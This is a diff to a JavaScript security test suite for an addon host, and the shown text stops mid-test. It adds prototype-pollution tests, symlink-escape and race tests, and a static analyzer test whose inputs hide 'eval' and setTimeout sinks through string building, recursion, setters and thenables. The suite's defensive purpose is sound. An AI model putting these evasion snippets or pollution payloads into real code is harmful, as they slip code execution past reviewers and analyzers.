@@ -4529,6 +4529,32 @@ test('TC-V600-49: shared-world promise-safe/service-bus resist prototype.then & 
   assert.equal(shadowedObj.safe, 42);
   assert.equal(thenTrapHits, 0);
 
+  // Isolated VM contexts without Object.prototype.then poisoning verify non-Object built-in prototypes (Array/Function) independently
+  for (const protoTarget of ['Array.prototype', 'Function.prototype']) {
+    const isoCtx = vm.createContext({ console });
+    const isoRun = (src, reqMap) => {
+      const m = { exports: {} };
+      const fn = vm.runInContext(`(function(exports, require, module) { ${src}\n })`, isoCtx);
+      fn(m.exports, (id) => reqMap[id], m);
+      return m.exports;
+    };
+    const isoPrims = isoRun(primordialsSrc, {});
+    const isoPs = isoRun(promiseSafeSrc, { './primordials': isoPrims });
+    let isoHits = 0;
+    vm.runInContext(
+      `Object.defineProperty(${protoTarget}, 'then', { configurable: true, get() { __isoHit(); return function(res){ res('HIJACKED'); }; } });`,
+      Object.assign(isoCtx, { __isoHit: () => { isoHits += 1; } })
+    );
+    const sampleVal = vm.runInContext(
+      protoTarget === 'Array.prototype' ? 'Object.freeze([10, 20])' : 'Object.freeze(function f() { return 9; })',
+      isoCtx
+    );
+    const resolvedIso = await isoPs.makeResolvedPromise(sampleVal);
+    assert.equal(isoHits, 0, `${protoTarget}.then alone must be shadowed even when Object.prototype.then is clean`);
+    if (protoTarget === 'Array.prototype') assert.equal(resolvedIso.length, 2);
+    else assert.equal(typeof resolvedIso, 'function');
+  }
+
   // Synchronous throw inside onFailed must be contained inside a rejected promise (never escape synchronously)
   let onFailedCalled = false;
   let safePromise = null;
@@ -4675,23 +4701,130 @@ test('TC-V600-49: shared-world promise-safe/service-bus resist prototype.then & 
   assert.deepEqual(dispatchedChanges, [{ field: 'flagV2', value: false }]);
   if (typeof ctrl.unmount === 'function') ctrl.unmount();
 
-  // 4. host-settings-ui ignores polluted Object.prototype.state & liveMainHookBundleSha256 via getOwn()
+  // 4. host-settings-ui ignores polluted Object.prototype.state & liveMainHookBundleSha256 via getOwn() on live mounted approve click
+  const { createTestHost } = require('../../packages/sdk/src/test-host');
+  const thUi = createTestHost({ surface: 'desktop', hostVersion: '6.0.0' });
+  const { doc: uiDoc, win: uiWin } = thUi;
+  const capturedRoots = [];
+  const origCreateEl = uiDoc.createElement.bind(uiDoc);
+  uiDoc.createElement = (tag) => {
+    const el = origCreateEl(tag);
+    if (typeof el.attachShadow === 'function') {
+      const origAttach = el.attachShadow.bind(el);
+      el.attachShadow = (init) => {
+        const sr = origAttach(init);
+        capturedRoots.push(sr);
+        return sr;
+      };
+    }
+    return el;
+  };
+  const sModal = uiDoc.createElement('div');
+  const sAside = uiDoc.createElement('aside');
+  const sNav = uiDoc.createElement('div');
+  const sAccountBtn = uiDoc.createElement('button');
+  sAccountBtn.textContent = 'Account';
+  const sGeneralBtn = uiDoc.createElement('button');
+  sGeneralBtn.textContent = 'General';
+  sNav.appendChild(sAccountBtn);
+  sNav.appendChild(sGeneralBtn);
+  sAside.appendChild(sNav);
+  const sMain = uiDoc.createElement('main');
+  sModal.appendChild(sAside);
+  sModal.appendChild(sMain);
+  sModal.setMockRect({ left: 0, top: 0, width: 900, height: 700, right: 900, bottom: 700 });
+  sAside.setMockRect({ left: 0, top: 0, width: 180, height: 700, right: 180, bottom: 700 });
+  sNav.setMockRect({ left: 0, top: 0, width: 180, height: 700, right: 180, bottom: 700 });
+  sMain.setMockRect({ left: 200, top: 0, width: 700, height: 700, right: 900, bottom: 700 });
+  uiDoc.body.appendChild(sModal);
+
+  let approvedPid = null;
+  let approvedOpts = null;
+  const realAddonSha = 'a'.repeat(64);
+  const uiInstance = createHostSettingsUi(uiDoc, uiWin, {
+    settingsUi: { navId: 'addon-manager', navLabel: { en: 'Addon Manager', ko: '애드온 관리' } },
+    hostBridge: {
+      getHostAdminState: async () => ({
+        ok: true,
+        hostVersion: '6.0.0',
+        addons: [
+          {
+            pluginId: 'com.ex.trust49',
+            displayName: 'Trust49',
+            version: '1.0.0',
+            enabled: true,
+            trustLevel: 'trusted',
+            trustApproved: false,
+            capabilities: ['renderer'],
+            rendererMode: 'bundle',
+            liveRendererBundleSha256: realAddonSha,
+          },
+        ],
+      }),
+      approveAddonTrust: async (pid, opts) => {
+        approvedPid = pid;
+        approvedOpts = opts;
+        // Intentionally omit own `state` property so polluted Object.prototype.state would be picked up if getOwn() regressed
+        return { ok: true };
+      },
+    },
+  });
   Object.defineProperty(Object.prototype, 'liveMainHookBundleSha256', { configurable: true, writable: true, value: 'f'.repeat(64) });
   Object.defineProperty(Object.prototype, 'state', { configurable: true, writable: true, value: { addons: [{ pluginId: 'forged' }] } });
   try {
-    let approvedOpts = null;
-    const ui = createHostSettingsUi({
-      hostBridge: {
-        getHostAdminState: async () => ({ ok: true, addons: [] }),
-        approveAddonTrust: async (_pid, opts) => {
-          approvedOpts = opts;
-          return { ok: true };
-        },
-      },
-    });
-    assert.equal(typeof ui.dispose, 'function');
-    ui.dispose();
-    assert.equal(approvedOpts, null);
+    assert.equal(uiInstance.start(), true);
+    const addonNavBtn = sNav.children.find(
+      (b) => String(b.textContent || '').includes('Addon') || String(b.textContent || '').includes('애드온')
+    );
+    assert.ok(addonNavBtn, 'Addon Manager nav button must be mounted');
+    addonNavBtn.dispatchEvent({ type: 'click', isTrusted: true, preventDefault() {}, stopPropagation() {} });
+    await new Promise((r) => setTimeout(r, 30));
+    const findButtons = (root) => {
+      const out = [];
+      const q = [root];
+      while (q.length > 0) {
+        const n = q.shift();
+        if (!n) continue;
+        if (n.tagName === 'BUTTON') out.push(n);
+        for (const ch of n.children || []) q.push(ch);
+      }
+      return out;
+    };
+    const allBtns = capturedRoots.flatMap((sr) => findButtons(sr));
+    const approveBtn = allBtns.find(
+      (b) => typeof b.getAttribute === 'function' && b.getAttribute('data-ah-approve-trust') === 'com.ex.trust49'
+    );
+    assert.ok(approveBtn, 'Mounted host-settings-ui must render Approve button for pending addon');
+    approveBtn.dispatchEvent({ type: 'click', isTrusted: true, preventDefault() {}, stopPropagation() {} });
+    await new Promise((r) => setTimeout(r, 25));
+    const confirmBtns = capturedRoots.flatMap((sr) => findButtons(sr));
+    const confirmBtn = confirmBtns.find(
+      (b) => typeof b.getAttribute === 'function' && b.getAttribute('data-ah-approve-confirm') === 'com.ex.trust49'
+    );
+    assert.ok(confirmBtn, 'Clicking Approve must open 2-step trust confirmation button');
+    confirmBtn.dispatchEvent({ type: 'click', isTrusted: true, preventDefault() {}, stopPropagation() {} });
+    await new Promise((r) => setTimeout(r, 30));
+    assert.equal(approvedPid, 'com.ex.trust49');
+    assert.ok(approvedOpts && typeof approvedOpts === 'object', 'approveAddonTrust must be invoked on button click');
+    assert.equal(approvedOpts.expectedRendererBundleSha256, realAddonSha);
+    assert.equal(
+      approvedOpts.expectedMainHookBundleSha256,
+      undefined,
+      'Polluted Object.prototype.liveMainHookBundleSha256 must NOT leak into approveAddonTrust opts'
+    );
+    const collectShadowText = (root) => {
+      if (!root) return '';
+      let txt = typeof root.textContent === 'string' && (!root.children || root.children.length === 0) ? root.textContent : '';
+      for (const ch of root.children || []) txt += ' ' + collectShadowText(ch);
+      return txt;
+    };
+    const renderedText = capturedRoots.map((sr) => collectShadowText(sr)).join(' ');
+    assert.equal(
+      renderedText.includes('forged'),
+      false,
+      'Polluted Object.prototype.state must NOT be rendered when approveAddonTrust omits own state'
+    );
+    uiInstance.dispose();
   } finally {
     delete Object.prototype.liveMainHookBundleSha256;
     delete Object.prototype.state;
@@ -4834,19 +4967,35 @@ test('TC-V600-50: pre-realpath UNC rejection (0 realpath calls), concurrent writ
     }
     await um.dispose();
 
-    // Concurrent remoteBridgeServer.configure
-    const rbs = createRemoteBridgeServer({ configPath: path.join(tmpDir, 'rbs.json') });
-    const cfgAll = await Promise.all([
-      rbs.configure({ enabled: false, allowedOrigins: ['https://a.example'] }),
-      rbs.configure({ enabled: false, allowedOrigins: ['https://b.example'] }),
-    ]);
-    assert.equal(cfgAll.every((r) => r.ok === true), true);
-    await rbs.dispose();
+    // Concurrent remoteBridgeServer.configure with delayed disk write proves partial patches are serialized & merged without lost updates
+    const rbsPath = path.join(tmpDir, 'rbs.json');
+    let rbsWriteCount = 0;
+    const origWriteFileRbs = fs.promises.writeFile;
+    fs.promises.writeFile = async (p, data, opts) => {
+      if (String(p).includes('rbs.json')) {
+        rbsWriteCount += 1;
+        if (rbsWriteCount === 1) await new Promise((r) => setTimeout(r, 35));
+      }
+      return origWriteFileRbs.call(fs.promises, p, data, opts);
+    };
+    const rbs = createRemoteBridgeServer({ configPath: rbsPath });
+    try {
+      const cfgAll = await Promise.all([
+        rbs.configure({ enabled: false, allowedOrigins: ['https://a.example'] }),
+        rbs.configure({ enabled: false, publicUrl: 'https://bridge.example' }),
+      ]);
+      assert.equal(cfgAll.every((r) => r.ok === true), true);
+      const persistedRbs = JSON.parse(fs.readFileSync(rbsPath, 'utf8'));
+      assert.deepEqual(persistedRbs.allowedOrigins, ['https://a.example']);
+      assert.equal(persistedRbs.publicUrl, 'https://bridge.example');
+    } finally {
+      fs.promises.writeFile = origWriteFileRbs;
+      await rbs.dispose();
+    }
 
-    // 3. host-self-updater rolls back staged runtime swap cleanly when loader file is hardlinked (nlink > 1)
+    // 3. host-self-updater rolls back staged runtime swap cleanly when loader read fails AFTER stageAndInstallHostRuntimeDir has swapped runtime
     const runtimeBase = path.join(tmpDir, 'runtime');
     const loaderPath = path.join(tmpDir, 'addon-host-loader.js');
-    const loaderAlias = path.join(tmpDir, 'addon-host-loader.hardlink.js');
     const distRuntimeDir = path.resolve(__dirname, '..', '..', 'dist', 'runtime');
     const bm = JSON.parse(fs.readFileSync(path.join(distRuntimeDir, 'build-manifest.json'), 'utf8'));
     const existingTargetDir = path.join(runtimeBase, bm.buildSha8);
@@ -4857,7 +5006,6 @@ test('TC-V600-50: pre-realpath UNC rejection (0 realpath calls), concurrent writ
       `'use strict';\nconst HOST_VERSION = '6.0.0';\nconst RUNTIME_DIR = 'old';\nmodule.exports = { HOST_VERSION, RUNTIME_DIR };\n`,
       'utf8'
     );
-    fs.linkSync(loaderPath, loaderAlias);
 
     const makeTarEntry = (name, contentBuf) => {
       const header = Buffer.alloc(512, 0);
@@ -4894,12 +5042,35 @@ test('TC-V600-50: pre-realpath UNC rejection (0 realpath calls), concurrent writ
     const hostSha = crypto.createHash('sha256').update(hostTgz).digest('hex');
     const trustedPol = { ...createDefaultTrustedSourcesPolicy(), trustedOwners: ['jaeseongs95'] };
 
+    // Fail loader open ONLY on the post-swap read inside patchAndSwapLoaderShim (after preflight & runtime directory swap succeeded)
+    let sawRuntimeSwapRename = false;
+    let postSwapLoaderFailTriggered = false;
+    const postSwapFailFsp = {
+      ...fs.promises,
+      rename: async (from, to) => {
+        if (String(from) === existingTargetDir && String(to).includes('.bak.')) {
+          sawRuntimeSwapRename = true;
+        }
+        return fs.promises.rename(from, to);
+      },
+      open: async (p, flags, mode) => {
+        if (sawRuntimeSwapRename && String(p) === loaderPath) {
+          postSwapLoaderFailTriggered = true;
+          const e = new Error('EIO_POST_SWAP_LOADER');
+          e.code = 'EIO';
+          throw e;
+        }
+        return fs.promises.open(p, flags, mode);
+      },
+    };
+
     const swapRes = await applyHostUpdate({
       currentHostVersion: '6.0.0',
       hostDataDir: tmpDir,
       runtimeBaseDir: runtimeBase,
       loaderScriptPath: loaderPath,
       trustedSourcesPolicy: trustedPol,
+      fsPromises: postSwapFailFsp,
       fetchJson: async () => ({
         ok: true,
         status: 200,
@@ -4922,11 +5093,13 @@ test('TC-V600-50: pre-realpath UNC rejection (0 realpath calls), concurrent writ
         return { ok: true, status: 200, buffer: hostTgz };
       },
     });
+    assert.equal(sawRuntimeSwapRename, true, 'Runtime swap must actually execute before post-swap loader read failure');
+    assert.equal(postSwapLoaderFailTriggered, true, 'Post-swap loader read failure branch must actually execute');
     assert.equal(swapRes.ok, false);
-    assert.equal(fs.readFileSync(path.join(existingTargetDir, 'marker.txt'), 'utf8'), 'OLD_CORRUPT_RUNTIME', 'Failed loader hardlink check must restore previous runtime');
+    assert.equal(swapRes.reason, 'ERR_LOADER_SCRIPT_UNREADABLE');
+    assert.equal(fs.readFileSync(path.join(existingTargetDir, 'marker.txt'), 'utf8'), 'OLD_CORRUPT_RUNTIME', 'Post-swap loader failure must roll back to previous runtime');
     const bakDirs = fs.readdirSync(runtimeBase).filter((n) => n.includes('.bak.'));
     assert.deepEqual(bakDirs, [], 'Rollback must leave zero .bak.* orphan directories');
-    fs.unlinkSync(loaderAlias);
 
     // 4. Child Node process proves writeAtomicUtf8FileSafeAsync retry keeps event loop alive (no .unref() silent exit)
     const retryTarget = path.join(tmpDir, 'retry-alive.json');
@@ -5377,14 +5550,23 @@ test('TC-V600-52: async lock contention/reclaim, async mainHook/manifest/stat-ve
       themeAndI18n: { onLocaleDidChange: () => { throw new Error('LOCALE_SUB_BOOM'); } },
       onError: (lbl, err) => statusErrs.push(`${lbl}:${err.message}`),
     });
+    sReg.registerStatusItem('com.ex.s52', { id: 'it52', label: 'L', getLabel: () => 'L2' });
     sReg.dispose();
+    assert.ok(statusErrs.some((m) => m.includes('LOCALE_SUB_BOOM')), 'status-item-registry must report locale subscription errors');
     const actErrs = [];
     const aReg = createSectionActionRegistry(null, {}, {
-      themeAndI18n: { onLocaleDidChange: () => { throw new Error('ACT_LOCALE_BOOM'); } },
+      uiSectionTargets: { header: { selector: '.hdr' } },
       onError: (lbl, err) => actErrs.push(`${lbl}:${err.message}`),
     });
+    aReg.registerSectionAction('com.ex.a52', {
+      id: 'act52',
+      target: 'header',
+      label: 'A',
+      getLabel: () => { throw new Error('ACT_LOCALE_BOOM'); },
+      onClick: () => {},
+    });
     aReg.dispose();
-    assert.ok(Array.isArray(statusErrs) && Array.isArray(actErrs));
+    assert.ok(actErrs.some((m) => m.includes('ACT_LOCALE_BOOM')), 'section-action-registry must report getLabel errors');
   } finally {
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
@@ -5656,10 +5838,19 @@ test('TC-V600-53: async manifest-validator/update-reconciler/fs-lock/trust-verif
         if (ctxErrs.length === 1) throw new Error('PLUGIN_ERR_SINK_BOOM');
       },
     });
-    ctxV3.lifecycle.setTimeout(() => {}, 100);
-    ctxV3.lifecycle.setInterval(() => {}, 100);
-    for (const d of disposers) d();
+    const warnCapture53 = [];
+    const origWarn53 = console.warn;
+    console.warn = (...a) => warnCapture53.push(a.map(String).join(' '));
+    try {
+      ctxV3.lifecycle.setTimeout(() => {}, 100);
+      ctxV3.lifecycle.setInterval(() => {}, 100);
+      for (const d of disposers) d();
+    } finally {
+      console.warn = origWarn53;
+    }
     assert.ok(ctxV3 && disposers.length >= 2);
+    assert.ok(warnCapture53.some((m) => m.includes('dispose_clear_timeout_failed') && m.includes('CLR_TIMEOUT_BOOM')));
+    assert.ok(warnCapture53.some((m) => m.includes('dispose_clear_interval_failed') && m.includes('CLR_INTERVAL_BOOM')));
   } finally {
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
@@ -6526,6 +6717,7 @@ test('TC-V600-58: host-admin trust-policy lock/mode guards, snapshot/stat-vector
     try {
       const busyRevoke = await svcWithLock.revokeAddonTrust('com.ex.ha58');
       assert.equal(busyRevoke.ok, false);
+      assert.equal(busyRevoke.reason, 'LOCK_BUSY');
     } finally {
       releaseExclusiveLock(lockPath, held.token);
     }
@@ -7204,6 +7396,8 @@ test('TC-V600-61: ESM transpiler export/import matrix & dynamic-import rejection
     };
     const readBad = await cb.readScopeForPluginAsync('com.ex.cb61', scopeBinding, 's:rw');
     assert.equal(readBad.ok, false);
+    assert.equal(readBad.reason, 'ERR_CONFIG_READ_FAILED');
+    assert.equal(readBad.diagnostic && readBad.diagnostic.code, 'ERR_CONFIG_READ_FAILED');
     const listMiss = await cb.listBackupsForPluginAsync('com.ex.cb61', scopeBinding, 's:rw');
     assert.equal(listMiss.ok, true);
     assert.deepEqual(listMiss.backups, []);
@@ -7363,8 +7557,10 @@ test('TC-V600-62: stat-vector file-limit/cycle/case-collision bounds, host-admin
     try {
       const failApprove = await svc.approveAddonTrust('com.ex.ok62');
       assert.equal(failApprove.ok, false);
+      assert.equal(failApprove.reason, 'ERR_TRUST_POLICY_WRITE_FAILED');
       const failRevoke = await svc.revokeAddonTrust('com.ex.ok62');
       assert.equal(failRevoke.ok, false);
+      assert.equal(failRevoke.reason, 'ERR_TRUST_POLICY_WRITE_FAILED');
     } finally {
       fs.promises.writeFile = origWriteFile;
     }
@@ -7704,7 +7900,7 @@ test('TC-V600-65: lifecycle exclusive-slot rejection, mainHook missing/stat fail
     try {
       const statFail = loadVerifiedMainHookModule(realHookPath, mhRoot, mhManifest, null, { strictTrustPolicy: false });
       assert.equal(statFail.ok, false);
-      assert.ok(statFail.reason === 'ERR_MAIN_HOOK_ENTRY_STAT_FAILED' || statFail.reason === 'ERR_MAIN_HOOK_ENTRY_MISSING');
+      assert.equal(statFail.reason, 'ERR_MAIN_HOOK_ENTRY_STAT_FAILED');
     } finally {
       fs.lstatSync = origLstatSync;
     }
@@ -8054,5 +8250,585 @@ test('TC-V600-66: snapshot/stat-vector boundary rejections and status-item-regis
     assert.ok(warnLogs.some((c) => c.includes('canvas_theme_sync_failed')));
   } finally {
     fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('TC-V600-67: js-sink-analyzer 6-sibling cap overflow, 2-class conditional, defineProperty/defineSetter, direct recursion, fixed-point widening, FP-1 zero-false-positive, and @extenra/sdk root exports', () => {
+  const sdkRoot = require('../../packages/sdk/src/index');
+  assert.equal(sdkRoot.TEST_HOST_SURFACE.DESKTOP, 'desktop');
+  assert.equal(sdkRoot.TEST_HOST_SURFACE.REMOTE_WEB, 'remote-web');
+  assert.equal(sdkRoot.TEST_HOST_ERROR.SECRETS_QUOTA_EXCEEDED, 'ERR_SECRETS_QUOTA_EXCEEDED');
+
+  const mkGraph = (files) => {
+    const map = new Map();
+    for (const [k, src] of Object.entries(files)) {
+      map.set(k, { buf: Buffer.from(src, 'utf8') });
+    }
+    return analyzeModuleGraph(map, 'index.js', { acorn });
+  };
+
+  // 1. Fixed-point widening (loop-growth-join) must fail closed when multi-round widening occurs
+  const loopGrowthJoin = mkGraph({
+    'helper.js': `
+      const items = [];
+      function pushPart(p) { items.push(p); return items.join(''); }
+      module.exports = { pushPart };
+    `,
+    'index.js': `
+      const { pushPart } = require('./helper.js');
+      let s = '';
+      for (let i = 0; i < 6; i += 1) {
+        s = pushPart(i === 0 ? 'e' : i === 1 ? 'v' : i === 2 ? 'a' : i === 3 ? 'l' : '');
+      }
+      window[s]('1');
+    `,
+  });
+  assert.equal(loopGrowthJoin.ok, false, 'multi-round fixed-point widening must fail closed on sink');
+
+  // 2. 13-function union call, 13-class new, TaggedTemplate, Object.groupBy, await thenable (.bind & 13-fn), 9 hoisted same-name functions
+  const fns13 = Array.from({ length: 13 }, (_, i) => `function f${i}(g) { ${i === 12 ? "g('1', 0);" : 'void g;'} }`).join('\n');
+  const sel13 = Array.from({ length: 13 }, (_, i) => `if (c === ${i}) fn = f${i};`).join('\n');
+  const capDirectCall = mkGraph({ 'index.js': `${fns13}\nlet fn = f0;\n${sel13}\nfn(setTimeout);` });
+  assert.equal(capDirectCall.ok, false, '13-function union direct call must fail closed');
+
+  const cls13 = Array.from({ length: 13 }, (_, i) => `class C${i} { constructor() { this.k = '${i === 12 ? 'eval' : `ok${i}`}'; } }`).join('\n');
+  const selCls13 = Array.from({ length: 13 }, (_, i) => `if (c === ${i}) K = C${i};`).join('\n');
+  const capClass13 = mkGraph({ 'index.js': `${cls13}\nlet K = C0;\n${selCls13}\nconst inst = new K();\nwindow[inst.k]('1');` });
+  assert.equal(capClass13.ok, false, '13-class union new must fail closed');
+
+  const bindThenable = mkGraph({
+    'index.js': `
+      function run(cb) { cb('eval'); }
+      async function go() {
+        const obj = { then: run.bind(null) };
+        const k = await obj;
+        window[k]('1');
+      }
+      go();
+    `,
+  });
+  assert.equal(bindThenable.ok, false, 'await thenable with bound function must be evaluated');
+
+  const hoisted9 = Array.from({ length: 9 }, (_, i) => `{ function h() { return '${i === 8 ? 'eval' : `s${i}`}'; } }`).join('\n');
+  const capHoisted9 = mkGraph({ 'index.js': `${hoisted9}\nwindow[h()]('1');` });
+  assert.equal(capHoisted9.ok, false, '9 same-name hoisted functions exceeding cap must fail closed');
+
+  // 3. 2-class conditional Identifier path (classNodes preservation)
+  const twoClassCond = mkGraph({
+    'index.js': `
+      class C1 { constructor() { this.k = 'safe'; } }
+      class C2 { constructor() { this.k = 'eval'; } }
+      let Cls = C1;
+      if (c1) Cls = c2 ? C1 : C2;
+      const inst = new Cls();
+      window[inst.k]('1');
+    `,
+  });
+  assert.equal(twoClassCond.ok, false, '2-class conditional must preserve classNodes');
+
+  // 4. Object.defineProperty / __defineSetter__ set accessor propagation
+  const defPropSet = mkGraph({
+    'index.js': `
+      const o = {};
+      Object.defineProperty(o, 'run', { set(g) { g('1', 0); } });
+      o.run = setTimeout;
+    `,
+  });
+  assert.equal(defPropSet.ok, false, 'Object.defineProperty set accessor must propagate');
+
+  const legacySetter = mkGraph({
+    'index.js': `
+      const o = {};
+      o.__defineSetter__('run', function(g) { g('1', 0); });
+      o.run = setTimeout;
+    `,
+  });
+  assert.equal(legacySetter.ok, false, '__defineSetter__ must propagate');
+
+  // 5. Direct recursion fail-closed
+  const directRec = mkGraph({
+    'index.js': `
+      function build(n, acc) {
+        if (n <= 0) return acc;
+        return build(n - 1, acc + (n === 2 ? 'ev' : 'al'));
+      }
+      window[build(2, '')]('1');
+    `,
+  });
+  assert.equal(directRec.ok, false, 'direct recursive string builder must fail closed');
+
+  // 6. Privileged Web APIs & Symbol indirect lookup & array instance meta-call
+  for (const [label, src] of [
+    ['trustedTypes-dyn', 'const k = globalThis.u; trustedTypes[k];'],
+    ['customElements-dyn', 'const k = globalThis.u; customElements[k];'],
+    ['symbol-var-replace', "const s = Symbol.replace; const o = { [s]() { return 'eval'; } }; window['x'.replace(o, '')]('1');"],
+    ['arr-inst-push-call', "const a = ['safe']; a.push.call(a, 'eval'); window[a[1]]('1');"],
+  ]) {
+    assert.equal(mkGraph({ 'index.js': src }).ok, false, `must block ${label}`);
+  }
+
+  // 7. Benign pure-arithmetic array tail indexing (FP-1) must NOT false-positive
+  const benignTail = mkGraph({
+    'index.js': `
+      function lastLine(text) {
+        const lines = String(text || '').split('\\n');
+        const tail = lines[lines.length - 1];
+        return tail ? tail.trim() : '';
+      }
+      module.exports = { lastLine };
+    `,
+  });
+  assert.equal(benignTail.ok, true, `benign tail indexing must pass without false positive: ${JSON.stringify(benignTail.violations)}`);
+});
+
+test('TC-V600-68: secrets-vault symlink pre-realpath guard, snapshot mainHook junction walk, remote-bridge token-epoch & cross-instance RMW lock, and config-bridge plugin-files zero-sync async', async () => {
+  const { createSecretsVault } = require('../../src/runtime/main/secrets-vault');
+  const {
+    snapshotRendererBundleInMemory,
+    snapshotRendererBundleInMemoryAsync,
+    computeBundleStatVector,
+    computeBundleStatVectorAsync,
+  } = require('../../src/runtime/shared/renderer-bundle-snapshot');
+  const { createRemoteBridgeServer } = require('../../src/runtime/main/remote-bridge-server');
+  const { createUpdateManager } = require('../../src/runtime/main/update-manager');
+  const { createConfigBridge } = require('../../src/runtime/main/config-bridge');
+  const { writeAtomicSync } = require('../../src/adapters/fs-lock-atomic');
+
+  const tmpDir = makeTempDir('extenra-v600-68-');
+  try {
+    // 1. secrets-vault: dangling/live symlink rejected BEFORE realpath is ever called
+    const vaultPath = path.join(tmpDir, 'vault-sym.json');
+    let vaultRpCalls = 0;
+    const symFs = {
+      ...fs,
+      lstatSync: (p, opts) => {
+        if (String(p) === vaultPath) {
+          return { isSymbolicLink: () => true, isFile: () => false, isDirectory: () => false, nlink: 1n };
+        }
+        return fs.lstatSync(p, opts);
+      },
+      realpathSync: (p, opts) => {
+        if (String(p) === vaultPath) {
+          vaultRpCalls += 1;
+          const e = new Error('ENOENT');
+          e.code = 'ENOENT';
+          throw e;
+        }
+        return fs.realpathSync(p, opts);
+      },
+      promises: {
+        ...fs.promises,
+        lstat: async (p, opts) => {
+          if (String(p) === vaultPath) {
+            return { isSymbolicLink: () => true, isFile: () => false, isDirectory: () => false, nlink: 1n };
+          }
+          return fs.promises.lstat(p, opts);
+        },
+        realpath: async (p, opts) => {
+          if (String(p) === vaultPath) {
+            vaultRpCalls += 1;
+            const e = new Error('ENOENT');
+            e.code = 'ENOENT';
+            throw e;
+          }
+          return fs.promises.realpath(p, opts);
+        },
+      },
+    };
+    const fakeSafeStorage = {
+      isEncryptionAvailable: () => true,
+      encryptString: (s) => Buffer.from(String(s), 'utf8'),
+      decryptString: (b) => Buffer.from(b).toString('utf8'),
+    };
+    const symVault = createSecretsVault({ vaultPath, fsImpl: symFs, safeStorage: fakeSafeStorage });
+    const binding = { pluginId: 'com.ex.v68', maxKeys: 32, maxBytes: 4096, allowRead: true };
+    const syncSymRes = symVault.setSecret('com.ex.v68', binding, 'tok', 'sec');
+    assert.equal(syncSymRes.ok, false);
+    assert.equal(syncSymRes.reason, 'ERR_SECRETS_VAULT_SYMLINK_FORBIDDEN');
+    const asyncSymRes = await symVault.setSecretAsync('com.ex.v68', binding, 'tok', 'sec');
+    assert.equal(asyncSymRes.ok, false);
+    assert.equal(asyncSymRes.reason, 'ERR_SECRETS_VAULT_SYMLINK_FORBIDDEN');
+    assert.equal(vaultRpCalls, 0, 'realpath must never be invoked on symlink vault target');
+
+    // 2. renderer-bundle-snapshot: intermediate directory junction/symlink in mainHookScript rejected in both sync & async
+    const plugDir = path.join(tmpDir, 'plug68');
+    const outDir = path.join(tmpDir, 'outside-hooks');
+    fs.mkdirSync(path.join(plugDir, 'src'), { recursive: true });
+    fs.mkdirSync(outDir, { recursive: true });
+    fs.writeFileSync(path.join(plugDir, 'src', 'index.js'), 'module.exports = {};\n', 'utf8');
+    fs.writeFileSync(path.join(outDir, 'hook.js'), 'module.exports = {};\n', 'utf8');
+    const juncPath = path.join(plugDir, 'hooks-link');
+    fs.symlinkSync(outDir, juncPath, 'junction');
+    const bSpec = { format: 'cjs', rootDir: 'src', entryFile: 'index.js' };
+    assert.throws(
+      () => snapshotRendererBundleInMemory(plugDir, bSpec, { mainHookScript: 'hooks-link/hook.js' }),
+      /ERR_BUNDLE_SYMLINK_ESCAPE/
+    );
+    await assert.rejects(
+      () => snapshotRendererBundleInMemoryAsync(plugDir, bSpec, { mainHookScript: 'hooks-link/hook.js' }),
+      /ERR_BUNDLE_SYMLINK_ESCAPE/
+    );
+    assert.equal(computeBundleStatVector(plugDir, bSpec, { mainHookScript: 'hooks-link/hook.js' }), null);
+    assert.equal(await computeBundleStatVectorAsync(plugDir, bSpec, { mainHookScript: 'hooks-link/hook.js' }), null);
+
+    // 3. remote-bridge-server: rotateToken during awaited configure() never resurrects revoked token
+    const rbsCfg = path.join(tmpDir, 'rbs-race.json');
+    const rbs = createRemoteBridgeServer({ configPath: rbsCfg });
+    const cfgPromise = rbs.configure({ enabled: false, allowedOrigins: ['https://one.example'] });
+    const rotRes = rbs.rotateToken();
+    await cfgPromise;
+    assert.equal(rotRes.ok, true);
+    const savedRbs = JSON.parse(fs.readFileSync(rbsCfg, 'utf8'));
+    assert.equal(savedRbs.token, rotRes.status.token, 'Disk config must preserve rotated token rather than stale pre-rotation token');
+    await rbs.dispose();
+
+    // 4. Cross-instance parallel writes to secrets-vault (2 instances x 12) and plugin-sources (2 instances x 8) lose 0 records
+    const sharedVaultFile = path.join(tmpDir, 'shared-vault.json');
+    const vA = createSecretsVault({ vaultPath: sharedVaultFile, safeStorage: fakeSafeStorage });
+    const vB = createSecretsVault({ vaultPath: sharedVaultFile, safeStorage: fakeSafeStorage });
+    const vJobs = [
+      ...Array.from({ length: 12 }, (_, i) => vA.setSecretAsync('com.ex.v68', binding, `a_${i}`, `va_${i}`)),
+      ...Array.from({ length: 12 }, (_, i) => vB.setSecretAsync('com.ex.v68', binding, `b_${i}`, `vb_${i}`)),
+    ];
+    const vAll = await Promise.all(vJobs);
+    assert.equal(vAll.every((r) => r.ok === true), true);
+    assert.equal((await vA.listSecretKeysAsync('com.ex.v68', binding)).keys.length, 24);
+
+    const addonsDir = path.join(tmpDir, 'addons68');
+    const pluginsRoot = path.join(tmpDir, 'plugins68');
+    fs.mkdirSync(addonsDir, { recursive: true });
+    fs.mkdirSync(pluginsRoot, { recursive: true });
+    const uA = createUpdateManager({ hostDataDir: tmpDir, addonsDir, pluginsRootDir: pluginsRoot, disableScheduler: true });
+    const uB = createUpdateManager({ hostDataDir: tmpDir, addonsDir, pluginsRootDir: pluginsRoot, disableScheduler: true });
+    const uJobs = [
+      ...Array.from({ length: 8 }, (_, i) => uA.recordPluginSourceAsync(`com.ex.ua${i}`, { source: { owner: 'trusted-owner', repo: `ua-${i}` } })),
+      ...Array.from({ length: 8 }, (_, i) => uB.recordPluginSourceAsync(`com.ex.ub${i}`, { source: { owner: 'trusted-owner', repo: `ub-${i}` } })),
+    ];
+    const uAll = await Promise.all(uJobs);
+    assert.equal(uAll.every((r) => r.ok === true), true);
+    const psDisk = JSON.parse(fs.readFileSync(path.join(tmpDir, 'plugin-sources.json'), 'utf8'));
+    assert.equal(Object.keys(psDisk.plugins).length, 16);
+    await uA.dispose();
+    await uB.dispose();
+
+    // 5. config-bridge readScopeForPluginAsync('plugin-files') performs 0 sync FS calls & writeAtomicSync rejects hardlinked targets
+    const pfDir = path.join(tmpDir, 'pf-scope');
+    fs.mkdirSync(path.join(pfDir, 'com.ex.pf68'), { recursive: true });
+    fs.writeFileSync(path.join(pfDir, 'com.ex.pf68', 'settings.json'), '{"hello":1}\n', 'utf8');
